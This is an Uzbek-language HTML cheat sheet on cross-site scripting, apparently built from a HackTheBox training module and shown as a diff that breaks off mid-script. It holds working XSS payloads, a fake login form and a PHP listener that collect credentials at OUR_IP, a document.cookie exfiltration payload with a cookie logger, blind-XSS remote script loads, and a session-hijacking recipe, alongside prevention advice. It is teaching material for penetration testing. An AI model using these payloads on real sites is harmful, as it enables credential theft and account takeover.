@@ -1,0 +1,498 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cross-Site Scripting (XSS) — To'liq Cheat Sheet</title>
+<style>
+:root{
+  --bg:#0b0e14; --panel:#131826; --panel2:#0f1420; --border:#232a3d;
+  --text:#dbe2ef; --muted:#8a94ac; --accent:#4fd1c5; --accent2:#7c9cff;
+  --warn:#f0b429; --danger:#ff6b6b; --ok:#6bdc8f; --code:#0d1117;
+}
+*{box-sizing:border-box;}
+body{
+  background:var(--bg); color:var(--text); font-family:'Segoe UI',system-ui,-apple-system,sans-serif;
+  margin:0; line-height:1.6;
+}
+header{
+  position:sticky; top:0; z-index:100; background:linear-gradient(180deg,var(--panel),var(--panel2));
+  border-bottom:1px solid var(--border); padding:18px 24px;
+}
+header h1{margin:0 0 4px 0; font-size:26px; color:var(--accent);}
+header p{margin:0; color:var(--muted); font-size:14px;}
+.bar{
+  position:sticky; top:78px; z-index:99; background:var(--panel2); border-bottom:1px solid var(--border);
+  padding:10px 24px; display:flex; gap:10px; align-items:center; flex-wrap:wrap;
+}
+#search{
+  flex:1; min-width:200px; background:var(--code); border:1px solid var(--border); color:var(--text);
+  padding:9px 14px; border-radius:8px; font-size:14px; outline:none;
+}
+#search:focus{border-color:var(--accent);}
+.btn{
+  background:var(--panel); border:1px solid var(--border); color:var(--text); padding:9px 14px;
+  border-radius:8px; cursor:pointer; font-size:13px; transition:.15s;
+}
+.btn:hover{border-color:var(--accent); color:var(--accent);}
+nav.toc{
+  position:sticky; top:138px; z-index:98; background:var(--bg); border-bottom:1px solid var(--border);
+  padding:10px 24px; display:flex; gap:8px; flex-wrap:wrap; font-size:12.5px;
+}
+nav.toc a{
+  color:var(--muted); text-decoration:none; padding:5px 10px; border:1px solid var(--border);
+  border-radius:20px; white-space:nowrap;
+}
+nav.toc a:hover{color:var(--accent); border-color:var(--accent);}
+main{max-width:1150px; margin:0 auto; padding:24px;}
+.card{
+  background:var(--panel); border:1px solid var(--border); border-radius:12px; margin-bottom:16px;
+  overflow:hidden;
+}
+.card summary{
+  cursor:pointer; padding:16px 20px; font-size:17px; font-weight:600; list-style:none;
+  display:flex; align-items:center; gap:10px; user-select:none;
+}
+.card summary::-webkit-details-marker{display:none;}
+.card summary:before{
+  content:"▸"; color:var(--accent); transition:.2s; display:inline-block;
+}
+.card[open] summary:before{transform:rotate(90deg);}
+.card .num{color:var(--accent2); font-weight:700;}
+.cardbody{padding:0 20px 20px 20px;}
+table{width:100%; border-collapse:collapse; margin:14px 0; font-size:13.5px;}
+th,td{border:1px solid var(--border); padding:8px 12px; text-align:left; vertical-align:top;}
+th{background:var(--panel2); color:var(--accent);}
+tr:nth-child(even){background:rgba(255,255,255,.015);}
+.codebox{
+  position:relative; background:var(--code); border:1px solid var(--border); border-radius:8px;
+  margin:12px 0;
+}
+.codebox pre{
+  margin:0; padding:14px 46px 14px 14px; overflow-x:auto; font-family:'Consolas','Cascadia Code',monospace;
+  font-size:13px; color:#c9d1d9; white-space:pre-wrap; word-break:break-word;
+}
+.cp{
+  position:absolute; top:8px; right:8px; background:var(--panel); border:1px solid var(--border);
+  color:var(--muted); padding:4px 8px; border-radius:6px; cursor:pointer; font-size:11px;
+}
+.cp:hover{color:var(--accent); border-color:var(--accent);}
+.warn,.tip,.info{
+  padding:12px 16px; border-radius:8px; margin:12px 0; font-size:13.5px; border-left:4px solid;
+}
+.warn{background:rgba(255,107,107,.08); border-color:var(--danger);}
+.tip{background:rgba(107,220,143,.08); border-color:var(--ok);}
+.info{background:rgba(124,156,255,.08); border-color:var(--accent2);}
+.toast{
+  position:fixed; bottom:24px; left:50%; transform:translateX(-50%) translateY(20px); opacity:0;
+  background:var(--accent); color:#06231f; padding:10px 20px; border-radius:8px; font-weight:600;
+  transition:.25s; pointer-events:none; z-index:999;
+}
+.toast.show{opacity:1; transform:translateX(-50%) translateY(0);}
+.hidden{display:none !important;}
+footer{text-align:center; color:var(--muted); padding:30px; font-size:13px;}
+a{color:var(--accent2);}
+code{background:var(--code); padding:2px 6px; border-radius:4px; font-size:.92em; color:#f0b429;}
+ul,ol{padding-left:22px;}
+li{margin-bottom:4px;}
+</style>
+</head>
+<body>
+<header>
+<h1>🕸️ Cross-Site Scripting (XSS) — To'liq Cheat Sheet</h1>
+<p>Stored/Reflected/DOM XSS, discovery (avtomatik+qo'lda), defacing, phishing, session hijacking, blind XSS, prevention. HTB "Cross-Site Scripting (XSS)" moduli asosida.</p>
+</header>
+
+<div class="bar">
+  <input id="search" type="text" placeholder="🔍 Qidirish: masalan 'stored', 'DOM', 'cookie', 'DOMPurify', 'blind xss'...">
+  <button class="btn" onclick="openAll()">Hammasini ochish</button>
+  <button class="btn" onclick="closeAll()">Hammasini yopish</button>
+</div>
+
+<nav class="toc">
+  <a href="#s1">1. Kirish</a>
+  <a href="#s2">2. XSS hujumlari</a>
+  <a href="#s3">3. XSS turlari</a>
+  <a href="#s4">4. Stored XSS</a>
+  <a href="#s5">5. Reflected XSS</a>
+  <a href="#s6">6. DOM XSS</a>
+  <a href="#s7">7. XSS Discovery</a>
+  <a href="#s8">8. Defacing</a>
+  <a href="#s9">9. Phishing</a>
+  <a href="#s10">10. Session Hijacking</a>
+  <a href="#s11">11. Blind XSS</a>
+  <a href="#s12">12. Prevention — Frontend</a>
+  <a href="#s13">13. Prevention — Backend</a>
+  <a href="#s14">14. Payload to'plami</a>
+  <a href="#s15">15. Pentest retseptlari</a>
+  <a href="#s16">16. Manbalar</a>
+</nav>
+
+<main>
+
+<details class="card" id="s1" open>
+<summary><span class="num">1.</span> Kirish — XSS nima?</summary>
+<div class="cardbody">
+<p><b>Cross-Site Scripting (XSS)</b> — foydalanuvchi kiritmasini to'g'ri sanitizatsiya qilmasligi natijasida sahifaga qo'shimcha JavaScript kod "yozib qo'yish" va uni client-side'da bajarish imkonini beruvchi zaiflik.</p>
+<p>Odatda veb-ilova backend serverdan HTML kod oladi va uni brauzerda render qiladi. Agar foydalanuvchi kiritmasi (masalan izoh/javob maydoni) to'g'ri filtrlanmasa, tajovuzkor qo'shimcha JS kod kiritishi mumkin — boshqa foydalanuvchi shu sahifani ko'rganda, bilmasdan turib zararli kodni bajaradi.</p>
+<div class="info">ℹ️ <b>Risk formulasi:</b> XSS backend serverga bevosita ta'sir qilmaydi (impact — past), lekin juda keng tarqalgan (probability — yuqori) → <b>Low impact + High probability = Medium risk</b>. Shuning uchun har doim aniqlash, tuzatish va oldini olish kerak.</p>
+<p><b>Mashhur real misollar:</b> Samy Worm (MySpace, 2005 — stored XSS orqali 1 million+ foydalanuvchiga tarqaldi), Twitter TweetDeck XSS (2014 — self-retweeting tweet 38,000+ marta retweet bo'ldi), Google qidiruv panelida va Apache serverda topilgan XSS zaifliklari.</p>
+</div>
+</details>
+
+<details class="card" id="s2">
+<summary><span class="num">2.</span> XSS orqali qanday hujumlar qilinadi?</summary>
+<div class="cardbody">
+<p>XSS brauzer JS dvigateli (masalan Chrome'dagi V8) doirasida ishlaydi — tizim darajasida kod bajara olmaydi va zamonaviy brauzerlarda faqat zaif sahifaning domeniga cheklangan. Shunga qaramay, keng doiradagi hujumlarga imkon beradi:</p>
+<ul>
+<li>Sessiya cookie'sini tajovuzkor serveriga yuborish (<b>session hijacking</b>)</li>
+<li>Foydalanuvchi nomidan API chaqiruvlarini bajarish (masalan parolni o'zgartirish)</li>
+<li>Sahifani buzish (<b>defacing</b>)</li>
+<li>Soxta login forma orqali kredensial o'g'irlash (<b>phishing</b>)</li>
+<li>Bitcoin mining, reklama ko'rsatish va boshqa zararli JS kodlar</li>
+</ul>
+<div class="warn">⚠️ Agar tadqiqotchi brauzerda binary zaiflik (masalan Chrome'dagi Heap overflow) topsa, XSS orqali shu exploit'ni bajarib, brauzer sandbox'idan chiqib, foydalanuvchi mashinasida kod bajarish ham mumkin.</div>
+</div>
+</details>
+
+<details class="card" id="s3">
+<summary><span class="num">3.</span> XSS turlari</summary>
+<div class="cardbody">
+<table>
+<tr><th>Tur</th><th>Tavsif</th></tr>
+<tr><td><b>Stored (Persistent) XSS</b></td><td>Eng kritik tur — kiritma backend bazada saqlanadi va har safar sahifa yuklanganda qayta ko'rsatiladi (masalan post/izoh)</td></tr>
+<tr><td><b>Reflected (Non-Persistent) XSS</b></td><td>Kiritma backend tomonidan qayta ishlanadi va darhol qaytariladi, lekin saqlanmaydi (masalan qidiruv natijasi/xato xabari)</td></tr>
+<tr><td><b>DOM-based XSS</b></td><td>Kiritma to'liq client-side'da (JavaScript orqali) qayta ishlanadi, backend'ga umuman yetib bormaydi (masalan URL anchor/hash parametri)</td></tr>
+</table>
+<div class="tip">💡 Stored XSS — eng xavfli, chunki sahifaga tashrif buyurgan HAR BIR foydalanuvchiga ta'sir qiladi va olib tashlash qiyin (bazadan payload'ni o'chirish kerak). Reflected/DOM XSS — vaqtinchalik, faqat maxsus tayyorlangan havolani bosgan foydalanuvchiga ta'sir qiladi.</div>
+</div>
+</details>
+
+<details class="card" id="s4">
+<summary><span class="num">4.</span> Stored XSS — amaliy misol</summary>
+<div class="cardbody">
+<p>To-Do List ilovasiga <code>test</code> deb kiritilsa, u sahifada ko'rsatiladi. Sanitizatsiya yo'q bo'lsa — zaif.</p>
+<div class="codebox"><button class="cp">Copy</button><pre>&lt;script&gt;alert(window.origin)&lt;/script&gt;</pre></div>
+<div class="info">ℹ️ <code>window.origin</code> ishlatilishi sababi: ko'p zamonaviy ilovalar cross-domain IFrame orqali kiritmani boshqaradi — static <code>1</code> o'rniga <code>window.origin</code> ko'rsatilsa, payload aniq qaysi domenda bajarilayotganini bildiradi.</div>
+<p><b>Agar <code>alert()</code> bloklangan bo'lsa, muqobil test payloadlar:</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre>&lt;plaintext&gt;
+&lt;!-- HTML'ni to'xtatib, qolganini oddiy matn sifatida ko'rsatadi --&gt;
+
+&lt;script&gt;print()&lt;/script&gt;
+&lt;!-- brauzer "chop etish" dialogini ochadi — kamdan-kam bloklanadi --&gt;</pre></div>
+<p>Payload sahifani yangilagandan keyin ham qayta ishga tushsa — bu <b>Stored/Persistent XSS</b> ekanligini tasdiqlaydi.</p>
+</div>
+</details>
+
+<details class="card" id="s5">
+<summary><span class="num">5.</span> Reflected XSS — amaliy misol</summary>
+<div class="cardbody">
+<p>Xato xabarida kiritma qaytarilsa (masalan <code>Task 'test' could not be added.</code>), bu reflected XSS uchun potentsial nishon.</p>
+<div class="codebox"><button class="cp">Copy</button><pre># Payload yuborilgach, xato xabari o'zgaradi:
+# Task '' could not be added.  (script tegi render qilinmagani uchun bo'sh)
+# Page source'da esa to'liq payload ko'rinadi:
+&lt;div style="padding-left:25px"&gt;Task '&lt;script&gt;alert(window.origin)&lt;/script&gt;' could not be added.&lt;/div&gt;</pre></div>
+<p><b>Non-persistent ekanligini aniqlash:</b> sahifani qayta yuklasang, xabar va payload yo'qoladi.</p>
+<p><b>Nishonni qanday nishonlash mumkin?</b> Firefox DevTools (<code>CTRL+I</code>) → Network tab orqali so'rov turi (GET/POST) aniqlanadi. GET so'rovlar parametrlarni URL'da yuboradi — shuning uchun payload bilan to'liq <b>URL</b> qurib, qurbonga yuboriladi. Qurbon shu URL'ni ochganda, payload avtomatik bajariladi.</div>
+</div>
+</details>
+
+<details class="card" id="s6">
+<summary><span class="num">6.</span> DOM XSS — Source va Sink</summary>
+<div class="cardbody">
+<p>DOM XSS to'liq client-side'da ishlaydi — hech qanday HTTP so'rov yubormaydi (DevTools Network tab'da hech narsa ko'rinmaydi). Kiritma odatda URL'ning <code>#</code> (hash) qismidan olinadi.</p>
+<p><b>Source</b> — kiritmani oluvchi JS obyekt (URL parametri, input maydon). <b>Sink</b> — kiritmani DOM obyektga yozuvchi funksiya. Agar Sink sanitizatsiya qilmasdan yozsa — XSS mavjud.</p>
+<table>
+<tr><th>JavaScript Sink funksiyalari</th><th>jQuery Sink funksiyalari</th></tr>
+<tr><td><code>document.write()</code></td><td><code>add()</code></td></tr>
+<tr><td><code>DOM.innerHTML</code></td><td><code>after()</code></td></tr>
+<tr><td><code>DOM.outerHTML</code></td><td><code>append()</code></td></tr>
+</table>
+<div class="codebox"><button class="cp">Copy</button><pre>// Source:
+var pos = document.URL.indexOf("task=");
+var task = document.URL.substring(pos + 5, document.URL.length);
+
+// Sink (sanitizatsiyasiz):
+document.getElementById("todo").innerHTML = "&lt;b&gt;Next Task:&lt;/b&gt; " + decodeURIComponent(task);</pre></div>
+<p><b>&lt;script&gt; teglari bloklangan holatda muqobil payload (img onerror):</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre>&lt;img src="" onerror=alert(window.origin)&gt;</pre></div>
+<div class="tip">💡 <code>innerHTML</code> ko'pincha <code>&lt;script&gt;</code> tegini bajarmaydi (xavfsizlik chorasi sifatida), lekin <code>onerror</code>/<code>onload</code> kabi event-handler atributlar orqali JS bajarish hali ham mumkin.</div>
+</div>
+</details>
+
+<details class="card" id="s7">
+<summary><span class="num">7.</span> XSS Discovery — zaiflikni aniqlash</summary>
+<div class="cardbody">
+<p><b>Avtomatlashtirilgan skanerlash:</b> Burp Pro/ZAP/Nessus kabi vositalar Passive Scan (client-side kodni tahlil qilib DOM XSS qidiradi) va Active Scan (turli payload yuborib trigger qilishga urinadi) rejimlarida ishlaydi.</p>
+<p><b>Ochiq kodli vositalar:</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre>git clone https://github.com/s0md3v/XSStrike.git
+cd XSStrike
+pip install -r requirements.txt
+
+python xsstrike.py -u "http://SERVER_IP:PORT/index.php?task=test"
+# [+] Payload: &lt;HtMl%09onPoIntERENTER+=+confirm()&gt;
+# [!] Efficiency: 100  [!] Confidence: 10</pre></div>
+<p>Boshqa mashhur vositalar: <b>Brute XSS</b>, <b>XSSer</b>.</p>
+<div class="warn">⚠️ Avtomatik vositalar har doim aniq emas — payload sahifaga kiritilgan bo'lsa ham bajarilmasligi mumkin. Har doim qo'lda tasdiqlash (manual verification) kerak.</div>
+<p><b>Qo'lda topish:</b> <a href="https://github.com/swisskyrepo/PayloadsAllTheThings" target="_blank">PayloadsAllTheThings</a> yoki <a href="https://github.com/payloadbox/xss-payload-list" target="_blank">PayloadBox</a>'dagi payload ro'yxatlarini birma-bir sinab ko'rish. Eslatma: XSS faqat HTML input maydonlarga emas, HTTP headerlarga ham (<code>Cookie</code>, <code>User-Agent</code>) kiritilishi mumkin — agar ularning qiymati sahifada ko'rsatilsa.</p>
+<p><b>Kod sharhlash (Code Review):</b> eng ishonchli usul — front-end va back-end kodni to'liq o'qib, kiritma qayerga borib qanday yozilishini (Source → Sink) kuzatish.</p>
+</div>
+</details>
+
+<details class="card" id="s8">
+<summary><span class="num">8.</span> Defacing — sahifani "buzish"</summary>
+<div class="cardbody">
+<p>Stored XSS orqali eng ko'p ishlatiladigan hujum turi — sahifa ko'rinishini o'zgartirib, "hack qilindi" xabarini qoldirish.</p>
+<table>
+<tr><th>Element</th><th>JS funksiyasi</th></tr>
+<tr><td>Fon rangi</td><td><code>document.body.style.background</code></td></tr>
+<tr><td>Fon rasmi</td><td><code>document.body.background</code></td></tr>
+<tr><td>Sahifa sarlavhasi</td><td><code>document.title</code></td></tr>
+<tr><td>Sahifa matni</td><td><code>DOM.innerHTML</code></td></tr>
+</table>
+<div class="codebox"><button class="cp">Copy</button><pre>&lt;script&gt;document.body.style.background = "#141d2b"&lt;/script&gt;
+&lt;script&gt;document.title = 'HackTheBox Academy'&lt;/script&gt;
+&lt;script&gt;document.getElementsByTagName('body')[0].innerHTML = "&lt;h1&gt;HACKED&lt;/h1&gt;"&lt;/script&gt;</pre></div>
+<div class="tip">💡 Butun body'ni almashtirishdan oldin HTML kodni lokal sinab ko'rish tavsiya etiladi. Payload sahifa manbasining oxiriga qo'shilgani uchun, asl kod ham ko'rinishda qolishi mumkin — lekin oddiy foydalanuvchi uchun sahifa to'liq "buzilgan" ko'rinadi.</div>
+</div>
+</details>
+
+<details class="card" id="s9">
+<summary><span class="num">9.</span> Phishing — soxta login forma orqali kredensial o'g'irlash</summary>
+<div class="cardbody">
+<p><b>Jarayon:</b> (1) XSS zaiflikni topish → (2) Soxta login forma HTML kodini tayyorlash → (3) <code>document.write()</code> bilan sahifaga kiritish → (4) Asl elementlarni olib tashlash → (5) Listener server bilan kredensiallarni ushlab qolish.</p>
+<div class="codebox"><button class="cp">Copy</button><pre>&lt;!-- Soxta login forma --&gt;
+&lt;h3&gt;Please login to continue&lt;/h3&gt;
+&lt;form action=http://OUR_IP&gt;
+    &lt;input type="username" name="username" placeholder="Username"&gt;
+    &lt;input type="password" name="password" placeholder="Password"&gt;
+    &lt;input type="submit" name="submit" value="Login"&gt;
+&lt;/form&gt;</pre></div>
+<p><b>XSS orqali kiritish (document.write, minify qilingan):</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre>document.write('&lt;h3&gt;Please login to continue&lt;/h3&gt;&lt;form action=http://OUR_IP&gt;&lt;input type="username" name="username" placeholder="Username"&gt;&lt;input type="password" name="password" placeholder="Password"&gt;&lt;input type="submit" name="submit" value="Login"&gt;&lt;/form&gt;');</pre></div>
+<p><b>Asl elementlarni tozalash (CTRL+SHIFT+C bilan id'ni topib):</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre>document.getElementById('urlform').remove();
+// Qolgan ortiqcha HTML'ni kommentariyga olish:
+...PAYLOAD... &lt;!--</pre></div>
+<p><b>Kredensiallarni ushlab olish uchun listener:</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre># Oddiy netcat (faqat ko'rish uchun, HTTP javob qaytarmaydi)
+sudo nc -lvnp 80
+
+# Tabiiy ko'rinish uchun PHP listener (kredensialni faylga yozib, asl sahifaga qaytaradi)
+mkdir /tmp/tmpserver && cd /tmp/tmpserver
+cat > index.php << 'EOF'
+&lt;?php
+if (isset($_GET['username']) && isset($_GET['password'])) {
+    $file = fopen("creds.txt", "a+");
+    fputs($file, "Username: {$_GET['username']} | Password: {$_GET['password']}\n");
+    header("Location: http://SERVER_IP/phishing/index.php");
+    fclose($file);
+    exit();
+}
+?&gt;
+EOF
+sudo php -S 0.0.0.0:80</pre></div>
+<div class="tip">💡 PHP listener qurbonni asl sahifaga qaytarib yuboradi — shunda ular "muvaffaqiyatli login qildim" deb o'ylab, shubhalanmaydi. Bu phishing simulyatsiyasi sifatida tashkilot xodimlarining xavfsizlik ongini baholash uchun ham ishlatiladi.</div>
+</div>
+</details>
+
+<details class="card" id="s10">
+<summary><span class="num">10.</span> Session Hijacking (Cookie Stealing)</summary>
+<div class="cardbody">
+<p>Zamonaviy ilovalar sessiyani cookie orqali saqlaydi. Agar tajovuzkor qurbonning cookie'sini olsa — parolni bilmasdan ularning akkauntiga kirishi mumkin.</p>
+<div class="codebox"><button class="cp">Copy</button><pre>// Cookie o'g'irlash payloadi (rasm so'rovi sifatida — kamroq shubhali ko'rinadi)
+new Image().src='http://OUR_IP/index.php?c='+document.cookie</pre></div>
+<p><b>Cookie'larni saralab faylga yozuvchi PHP skript:</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre>&lt;?php
+if (isset($_GET['c'])) {
+    $list = explode(";", $_GET['c']);
+    foreach ($list as $key =&gt; $value) {
+        $cookie = urldecode($value);
+        $file = fopen("cookies.txt", "a+");
+        fputs($file, "Victim IP: {$_SERVER['REMOTE_ADDR']} | Cookie: {$cookie}\n");
+        fclose($file);
+    }
+}
+?&gt;</pre></div>
+<p><b>O'g'irlangan cookie bilan kirish:</b> Firefox DevTools → <code>Shift+F9</code> (Storage) → "+" tugmasi → <code>Name</code> (= dan oldingi qism) va <code>Value</code> (= dan keyingi qism) kiritiladi → sahifani yangilash → qurbon sifatida kirish.</p>
+<div class="warn">⚠️ <code>HttpOnly</code> cookie flag o'rnatilgan bo'lsa, <code>document.cookie</code> orqali cookie o'qib bo'lmaydi — bu ushbu hujumning asosiy himoya chorasi (13-bo'limga qarang).</div>
+</div>
+</details>
+
+<details class="card" id="s11">
+<summary><span class="num">11.</span> Blind XSS — ko'rmagan sahifada zaiflik aniqlash</summary>
+<div class="cardbody">
+<p><b>Blind XSS</b> — zaiflik biz kira olmaydigan sahifada (masalan Admin panel) ishga tushadi. Odatiy misollar: Contact Form, User Details, Support Tickets, HTTP User-Agent header.</p>
+<p><b>Muammo:</b> (1) qaysi maydon zaifligini bilmaymiz, (2) qaysi payload ishlashini bilmaymiz — chunki natijani ko'ra olmaymiz.</p>
+<p><b>Yechim — masofaviy skript yuklash orqali "signal" olish:</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre>&lt;script src="http://OUR_IP/username"&gt;&lt;/script&gt;
+&lt;!-- Har bir maydon uchun boshqa yo'l nomi ishlatiladi, shunday qilib
+     /username ga so'rov kelsa — aynan shu maydon zaif ekanini bilamiz --&gt;</pre></div>
+<p><b>Keng qo'llaniladigan Blind XSS payload variantlari:</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre>&lt;script src=http://OUR_IP&gt;&lt;/script&gt;
+'&gt;&lt;script src=http://OUR_IP&gt;&lt;/script&gt;
+"&gt;&lt;script src=http://OUR_IP&gt;&lt;/script&gt;
+&lt;script&gt;$.getScript("http://OUR_IP")&lt;/script&gt;</pre></div>
+<div class="tip">💡 Email maydon odatda front+backend'da validatsiya qilinadi (regex bilan) — zaif emas, shuning uchun test qilishni o'tkazib yuborish mumkin. Parol maydon ham odatda hash'langani uchun ko'rinmaydi — bu ham kam samarali nishon.</div>
+<div class="info">ℹ️ Blind XSS'da DOM XSS turi ko'proq uchraydi, chunki agar manba kodga (masalan DOM XSS orqali) kirish imkoni bo'lsa, aniq ishlaydigan payload yozish osonroq.</div>
+</div>
+</details>
+
+<details class="card" id="s12">
+<summary><span class="num">12.</span> Oldini olish — Frontend</summary>
+<div class="cardbody">
+<p><b>Input Validation</b> — regex yordamida kutilgan formatni tekshirish:</p>
+<div class="codebox"><button class="cp">Copy</button><pre>function validateEmail(email) {
+    const re = /^(([^&lt;&gt;()[\]\\.,;:\s@\"]+(\.[^&lt;&gt;()[\]\\.,;:\s@\"]+)*)|(\".+\"))@...$/;
+    return re.test($("#login input[name=email]").val());
+}</pre></div>
+<p><b>Input Sanitization</b> — maxsus belgilarni escape qilish (<a href="https://github.com/cure53/DOMPurify" target="_blank">DOMPurify</a> kutubxonasi):</p>
+<div class="codebox"><button class="cp">Copy</button><pre>&lt;script type="text/javascript" src="dist/purify.min.js"&gt;&lt;/script&gt;
+let clean = DOMPurify.sanitize(dirty);</pre></div>
+<p><b>Qochish kerak bo'lgan to'g'ridan-to'g'ri kiritish joylari:</b> <code>&lt;script&gt;</code>, <code>&lt;style&gt;</code>, tag atributlari (<code>&lt;div name='INPUT'&gt;</code>), HTML kommentariyalar.</p>
+<p><b>Xavfli (raw text yozuvchi) funksiyalar:</b> <code>DOM.innerHTML</code>, <code>DOM.outerHTML</code>, <code>document.write()</code>, <code>document.writeln()</code>, <code>document.domain</code>; jQuery'da: <code>html()</code>, <code>parseHTML()</code>, <code>append()</code>, <code>prepend()</code>, <code>after()</code>, <code>before()</code>, <code>replaceWith()</code> va h.k.</p>
+</div>
+</details>
+
+<details class="card" id="s13">
+<summary><span class="num">13.</span> Oldini olish — Backend</summary>
+<div class="cardbody">
+<div class="warn">⚠️ Frontend validatsiya oson chetlab o'tiladi (custom GET/POST so'rov orqali) — har doim backend'da ham validatsiya/sanitizatsiya shart.</div>
+<p><b>Input Validation (PHP):</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre>if (filter_var($_GET['email'], FILTER_VALIDATE_EMAIL)) {
+    // vazifani bajarish
+} else {
+    // kiritmani rad etish - ko'rsatmaslik
+}</pre></div>
+<p><b>Input Sanitization (PHP / NodeJS):</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre>addslashes($_GET['email']);  // PHP
+
+import DOMPurify from 'dompurify';  // NodeJS
+var clean = DOMPurify.sanitize(dirty);</pre></div>
+<p><b>Output HTML Encoding</b> — maxsus belgilarni HTML kodiga o'girish (<code>&lt;</code> → <code>&amp;lt;</code>):</p>
+<div class="codebox"><button class="cp">Copy</button><pre>htmlentities($_GET['email']);  // PHP
+
+import encode from 'html-entities';  // NodeJS
+encode('&lt;'); // -&gt; '&amp;lt;'</pre></div>
+<p><b>Server konfiguratsiyasi:</b></p>
+<table>
+<tr><th>Chora</th><th>Vazifasi</th></tr>
+<tr><td>HTTPS (butun domen)</td><td>Trafikni shifrlaydi, MITM orqali cookie/kredensial o'g'irlashni oldini oladi</td></tr>
+<tr><td><code>X-Content-Type-Options: nosniff</code></td><td>Brauzer Content-Type'ni "aniqlab" boshqa turda bajarishini oldini oladi</td></tr>
+<tr><td><code>Content-Security-Policy: script-src 'self'</code></td><td>Faqat o'z domenidan skriptlarni ishga tushirishga ruxsat beradi</td></tr>
+<tr><td><code>HttpOnly</code> + <code>Secure</code> cookie flaglar</td><td>JavaScript orqali cookie o'qishni bloklaydi, faqat HTTPS orqali yuborishni ta'minlaydi</td></tr>
+<tr><td>Web Application Firewall (WAF)</td><td>HTTP so'rovlardagi injection'larni avtomatik aniqlab rad etadi</td></tr>
+</table>
+</div>
+</details>
+
+<details class="card" id="s14">
+<summary><span class="num">14.</span> Foydali XSS payload to'plami</summary>
+<div class="cardbody">
+<div class="codebox"><button class="cp">Copy</button><pre># Asosiy test
+&lt;script&gt;alert(window.origin)&lt;/script&gt;
+
+# script tegi bloklanganda (img/svg orqali)
+&lt;img src=x onerror=alert(window.origin)&gt;
+&lt;svg onload=alert(window.origin)&gt;
+
+# Single-quote/double-quote atributdan chiqish
+'&gt;&lt;script&gt;alert(window.origin)&lt;/script&gt;
+"&gt;&lt;script&gt;alert(window.origin)&lt;/script&gt;
+
+# Event-handler asoslangan (script siz)
+&lt;body onload=alert(window.origin)&gt;
+&lt;input autofocus onfocus=alert(window.origin)&gt;
+&lt;details open ontoggle=alert(window.origin)&gt;
+
+# javascript: protokoli (href/action ichida)
+javascript:alert(window.origin)
+
+# Masofaviy skript yuklash (blind XSS uchun)
+&lt;script src=http://OUR_IP&gt;&lt;/script&gt;
+
+# Filtrlash/sanitizatsiyadan chetlab o'tish uchun case-mixing
+&lt;ScRiPt&gt;alert(window.origin)&lt;/sCrIpT&gt;</pre></div>
+<div class="tip">💡 To'liq va yangilanib turuvchi payload ro'yxati uchun: <a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XSS%20Injection" target="_blank">PayloadsAllTheThings — XSS Injection</a>.</div>
+</div>
+</details>
+
+<details class="card" id="s15">
+<summary><span class="num">15.</span> Amaliy pentest retseptlari</summary>
+<div class="cardbody">
+<p><b>1. To'liq XSS workflow (yangi nishon):</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre># 1) Har bir input maydon/parametrni aniqlash (forma, URL parametr, header)
+# 2) Asosiy test payload bilan tekshirish
+&lt;script&gt;alert(window.origin)&lt;/script&gt;
+
+# 3) Payload sahifa source'da/renderda qanday ko'rinayotganini tekshirish (CTRL+U, CTRL+SHIFT+C)
+# 4) Turini aniqlash: sahifani yangilab (Stored?), Network tab'da so'rov turini ko'rib (Reflected/DOM?)
+# 5) Agar oddiy payload ishlamasa — filtrlash mantiqiga mos muqobil payload sinash (14-bo'lim)
+# 6) Avtomatik vosita bilan tekshirish
+python xsstrike.py -u "http://target/page?param=test"</pre></div>
+<p><b>2. Session Hijacking to'liq zanjiri:</b></p>
+<div class="codebox"><button class="cp">Copy</button><pre># 1) PHP listener tayyorlash
+mkdir /tmp/tmpserver && cd /tmp/tmpserver
+# index.php (cookie'ni faylga yozadi) + script.js (cookie'ni yuboradi)
+sudo php -S 0.0.0.0:80
+
+# 2) XSS payload orqali script.js'ni yuklash
+&lt;script src=http://OUR_IP/script.js&gt;&lt;/script&gt;
+
+# 3) cookies.txt faylidan o'g'irlangan cookie'ni olish
+# 4) Firefox Storage (Shift+F9) orqali cookie'ni qo'yib, qurbon sifatida kirish</pre></div>
+<div class="warn">⚠️ Faqat avtorizatsiya qilingan pentest/bug bounty doirasida, yozma ruxsat bilan qo'llang. Haqiqiy foydalanuvchilarni ularning roziligisiz nishonlash huquqiy jihatdan jinoyat hisoblanadi.</div>
+</div>
+</details>
+
+<details class="card" id="s16">
+<summary><span class="num">16.</span> Manbalar</summary>
+<div class="cardbody">
+<ul>
+<li><a href="https://owasp.org/www-community/attacks/xss/" target="_blank">OWASP — Cross Site Scripting (XSS)</a></li>
+<li><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XSS%20Injection" target="_blank">PayloadsAllTheThings — XSS Injection</a></li>
+<li><a href="https://github.com/payloadbox/xss-payload-list" target="_blank">PayloadBox — XSS Payload List</a></li>
+<li><a href="https://github.com/s0md3v/XSStrike" target="_blank">XSStrike — avtomatik XSS skaner</a></li>
+<li><a href="https://github.com/cure53/DOMPurify" target="_blank">DOMPurify — XSS sanitizatsiya kutubxonasi</a></li>
+<li><a href="https://portswigger.net/web-security/cross-site-scripting" target="_blank">PortSwigger Web Security Academy — XSS</a></li>
+</ul>
+</div>
+</details>
+
+</main>
+
+<footer>HTB Bug Bounty Hunter Path 2025.5 — Cross-Site Scripting (XSS) To'liq Cheat Sheet | Faqat ta'lim va avtorizatsiya qilingan test maqsadlarida foydalaning</footer>
+
+<div class="toast" id="toast">Nusxalandi!</div>
+
+<script>
+function openAll(){document.querySelectorAll('details.card').forEach(d=>d.open=true);}
+function closeAll(){document.querySelectorAll('details.card').forEach(d=>d.open=false);}
+
+document.querySelectorAll('.codebox').forEach(box=>{
+  const btn = box.querySelector('.cp');
+  const pre = box.querySelector('pre');
+  btn.addEventListener('click', ()=>{
